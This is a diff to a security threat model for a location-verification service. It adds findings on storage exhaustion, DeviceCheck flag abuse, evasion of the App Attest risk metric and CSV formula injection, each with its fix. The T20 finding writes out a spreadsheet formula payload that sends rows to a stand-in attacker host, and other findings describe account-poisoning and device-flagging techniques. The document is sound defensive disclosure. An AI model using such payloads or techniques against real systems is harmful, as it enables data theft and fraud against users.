@@ -2,7 +2,9 @@
 
 Scope: the protocol, the backend, both SDKs and the customer integration as they stood at
 commit `e4fb5d2`. T1–T8 and part of T11 have since been fixed; each finding ends with its
-status, and the table's last column summarises it. File references in the findings describe
+status, and the table's last column summarises it. T17–T20 come from a security review of the
+code added after that commit (device reputation, the learning dataset, the radio check) and are
+fixed. File references in the findings describe
 the code before the fixes. Findings marked **verified** were checked in the code (file references
 below); the rest are design-level. Severities assume a customer using GeoVerify to gate
 something worth money (payouts, check-ins, geo-restricted content, fraud decisions).
@@ -58,7 +60,7 @@ Ranked by impact on decision integrity, then availability.
 | T2 | **High** | The verification level is chosen by the client and is not in the decision token | Fixed |
 | T3 | **High** | Decision tokens are not bound to the customer's user or session (token transplant, location relay) | Fixed (transplant); relay mitigated |
 | T4 | **High** (availability) | One attacker can exhaust a tenant's shared challenge budget; per-IP limits are per IPv6 address | Fixed in the backend; edge limits are deployment work |
-| T5 | Medium | History and impossible-travel are keyed on a client-generated install ID | Fixed when the customer passes `subject` |
+| T5 | Medium | History and impossible-travel are keyed on a client-generated install ID; an app-supplied `subject` let anyone who knew an account handle poison that account | Fixed when the customer registers the context with its `subject` |
 | T6 | Medium | iOS: App Attest turns a jailbroken device into a signing oracle; no fraud-metric or farm detection | Mitigated (inherent residue) |
 | T7 | Medium | Android: Play Integrity checks use the device tier only; farm and risky-app signals are ignored | Fixed (weights uncalibrated) |
 | T8 | Medium | "Production" mode enforces only the signing key; unsafe dev settings are accepted | Fixed |
@@ -70,6 +72,10 @@ Ranked by impact on decision integrity, then availability.
 | T14 | Medium | The event store is a new long-lived dataset (pseudonymous keys, coarse location, 90 days) | Mitigated by design; access control is deployment work |
 | T15 | Low | Outcome labels are customer-supplied: a tenant can mislabel its own verifications | Accepted while labels change no decision |
 | T16 | Medium | The radio check (Wi-Fi/cell vs. GPS) rests on device-reported identifiers and third-party position data | Mitigated by design (score only); inherent residue on rooted devices |
+| T17 | Medium (availability) | Verifications naming unknown or reused challenges were stored and logged to the dataset; nothing capped them | Fixed |
+| T18 | Low | The DeviceCheck "bad device" bit is set on whatever device token the evidence carries, not necessarily the attesting device's | Mitigated (one flag per App Attest key); no full fix exists |
+| T19 | Medium | Dropping or forging the App Attest receipt escaped the fraud risk metric | Fixed |
+| T20 | Medium | Client-supplied strings reached the dataset CSV export unescaped (spreadsheet formula injection) | Fixed |
 
 ### T1. Attestation downgrade at `standard` (verified)
 
@@ -186,9 +192,23 @@ exposed outside the device and backend.
 (after registration) or the customer account (via T3's context). Rate-limit new install
 IDs per IP or network.
 
-*Status: fixed when the customer passes `subject`.* History and attestation state are kept
-per install and per `subject` (tenant-wide, `backend/src/history/subjects.ts`), so rotating
-the install ID no longer resets impossible travel or the downgrade rule for that account. On
+*Status: fixed when the customer registers the context with its `subject`.* History and
+attestation state are kept per install and per `subject` (tenant-wide,
+`backend/src/history/subjects.ts`), so rotating the install ID no longer resets impossible travel
+or the downgrade rule for that account.
+
+The first version of this fix took `subject` from the app's challenge request and wrote account
+state under it before the customer checked anything. The handle is stable and appears as `subj`
+in every token the account's app receives, so anyone who learned it could verify far away under
+it (the victim's next check then gets `IMPOSSIBLE_TRAVEL`) or mark the account as attested (the
+victim's unattested checks then get `attestation.downgrade`). Now the customer backend registers
+each one-time `context` with the account's `subject` through the secret-key
+`POST /v1/verification-contexts` (docs/protocol.md §4.1). A challenge naming a registered context
+takes the subject from the registration (`400 subject_mismatch` if the app names another), and
+only such a bound subject reads or writes account state. A subject the app names on its own is
+still echoed as `subj` but touches no account state. The first install to claim a context owns
+it until it expires (10 minutes; SDK retries reuse it), so stealing a victim's binding needs that
+victim's one-time context, not just their handle. On
 iOS, an App Attest key is bound to one install, so a new install ID costs a new attested
 key, which the registration limit and Apple's risk metric count (T6). Remaining: without a
 `subject`, an attacker who does not attest can still rotate install IDs, though since T1
@@ -208,7 +228,7 @@ to detect devices with abnormal key counts. Cap keys per device or IP over time.
 `high`, make jailbreak indicators reject rather than score.
 
 *Status: mitigated.* The App Attest risk metric is scored (`attestation.risk_metric`, from
-receipt refreshes). Key registrations are capped per IP or /64 per day
+receipt refreshes; T19 closed a way around it). Key registrations are capped per IP or /64 per day
 (`appAttestRegistrationsPerDayPerIp`, default 50; raise it behind carrier-grade NAT). Policy
 `compromisedDeviceAction: "reject"` makes root, jailbreak and hooking indicators reject. It
 is opt-in at both levels: AGENT.md §18 forbids treating jailbreak detection as absolute, and
@@ -351,6 +371,64 @@ disagree widen the static locator's estimate; nothing radio-specific is stored (
 *Not done:* a per-tenant radio map learned from attested, VERIFIED fixes would remove the Google
 dependency and detect replayed scans that contradict recent ones; latency-based checks (round
 trip to nearby infrastructure) do not depend on device-reported data at all.
+
+### T17. Unbounded storage from requests with no valid challenge (verified)
+
+A `POST /v1/verifications` naming a made-up `challenge_id` was hard-rejected, but each rejection
+still signed a token, stored a verification record for 24 hours, appended a dataset event and
+kept an index entry for the event retention (90 days). A challenge already used could also be
+resubmitted with new bodies until it expired, each a new stored rejection. Only the public client
+key was needed. Measured at the default per-IP limit, one IP added about 57 MB of heap a day and
+about 1.9 GB of disk over the retention period, and junk rows flooded the learning dataset.
+
+*Status: fixed.* Unknown, foreign and reused challenges still get a signed `REJECTED` answer
+(`CHALLENGE_INVALID`, `REPLAY_DETECTED`), but no record (`GET /v1/verifications/{id}` answers 404)
+and no dataset event; replays are counted in `geoverify_replays_total`. Everything still stored
+needs a consumed challenge, which the challenge limits bound. The in-memory record store is capped
+(200 000 records, oldest first). An unreadable event file no longer crashes startup.
+
+### T18. Flagging someone else's device (verified)
+
+With `deviceCheckFlag` on, a `REJECTED` decision with a valid App Attest assertion and a hard-fraud
+rule sets a DeviceCheck bit on the device token carried in the evidence. Nothing ties that token to
+the device whose key signed: Apple offers no link between DeviceCheck tokens and App Attest keys.
+An attacker with the genuine app on their own iPhone and a victim's token for the same developer
+team can submit simulated evidence carrying it, and the victim gets `DEVICE_REPUTATION_RISK` for
+six months. Getting a victim's token is the hard part; Apple documents neither how tokens could be
+obtained nor how long they stay valid.
+
+*Status: mitigated.* Each App Attest key sets at most one flag, so each victim costs the attacker a
+new key, which raises their own device's risk metric (T6) and counts against the registration
+limit. The flag only adds risk (`SUSPICIOUS`), never rejects, and flagging is opt-in per app.
+*Residual:* a determined attacker can still flag a few devices. Turn flagging off if that is
+unacceptable for your users.
+
+### T19. Escaping the App Attest risk metric (verified)
+
+The receipt in an App Attest attestation is outside the nonce Apple signs, and registration stored
+whatever arrived. With no receipt the key was never refreshed with Apple, so it never got a risk
+metric. A forged receipt with a far-future "not before" time stopped refreshes silently, because
+that time was read without verifying the receipt. A garbage receipt was rejected by Apple and
+retried daily for ever. A device farm hooking the SDK or proxying the call used a key indefinitely
+with no device-reputation score.
+
+*Status: fixed.* Registration refuses an attestation without a receipt. The unverified not-before
+time is capped at 24 hours. Apple's acceptance of the receipt (a new receipt or "not modified") is
+recorded per key; a key with none 72 hours after registration gets
+`attestation.risk_metric_unavailable` (score 30, `DEVICE_REPUTATION_RISK`), when the risk metric is
+configured. Receipt chains now require CA certificates above an end-entity signer, so an ordinary
+certificate under Apple Root CA - G3 cannot pose as the receipt signer's issuer. Client receipts are
+still never trusted on their own: only Apple's answer is.
+
+### T20. Formula injection in the dataset export (verified)
+
+The device model, app version and SDK version come from client evidence with only a length check,
+and were exported as CSV cells as they were. A cell such as `=HYPERLINK("https://evil/?"&A2,"x")`
+runs when the data team opens the export in Excel, LibreOffice or Google Sheets, and can send other
+rows (pseudonymous keys, coarse cells, fraud labels) to the attacker.
+
+*Status: fixed.* String cells starting with `=`, `+`, `-`, `@`, tab or carriage return are prefixed
+with `'` and quoted. Numbers are unchanged.
 
 ## 5. Customer-integration risks
 
